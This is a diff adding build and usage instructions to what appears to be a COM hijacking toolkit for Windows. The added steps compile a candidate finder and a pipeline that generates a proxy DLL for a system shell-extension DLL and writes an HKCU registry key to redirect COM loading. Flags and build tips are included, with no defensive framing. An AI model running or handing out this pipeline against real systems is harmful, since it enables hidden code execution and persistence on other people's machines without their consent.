@@ -13,3 +13,28 @@ g++ -o generate_registry.exe generate_registry.cpp -static -mconsole -municode
 
 Building COM Hijack DLL:
 python generate_proxy.py C:\Windows\system32\desktopshellext.dll desktopshellext
+
+compiling the com_hijack_candidates.cpp
+
+g++ -std=c++17 -O2 -Wall -Wextra com_hijack_candidates.cpp -o com_hijack_candidates.exe
+.\com_hijack_candidates.exe Logfile.csv candidates.csv --require-dll
+
+Full pipeline (recommended):-
+
+1. Put one candidates.csv row into input.txt
+2. Open x64 Native Tools for Visual Studio Command Prompt in the project directory
+3. Build and run the pipeline:
+
+g++ -std=c++17 -O2 -Wall -Wextra com_hijack_pipeline.cpp -o com_hijack_pipeline.exe -static -mconsole -ladvapi32
+py -3 -m pip install pefile
+.\com_hijack_pipeline.exe input.txt --python py
+
+Optional flags:
+  --output-dir build       Proxy build directory (default: build)
+  --python py              Python executable (use "py" if MSYS python lacks pefile)
+  --skip-build             Only generate proxy sources
+  --skip-registry          Build proxy DLL but do not write HKCU key
+
+Notes:
+  - Do NOT pass -municode with g++/MinGW; it causes "undefined reference to wWinMain".
+  - Run from x64 Native Tools for Visual Studio Command Prompt so ml64.exe and cl.exe are on PATH.
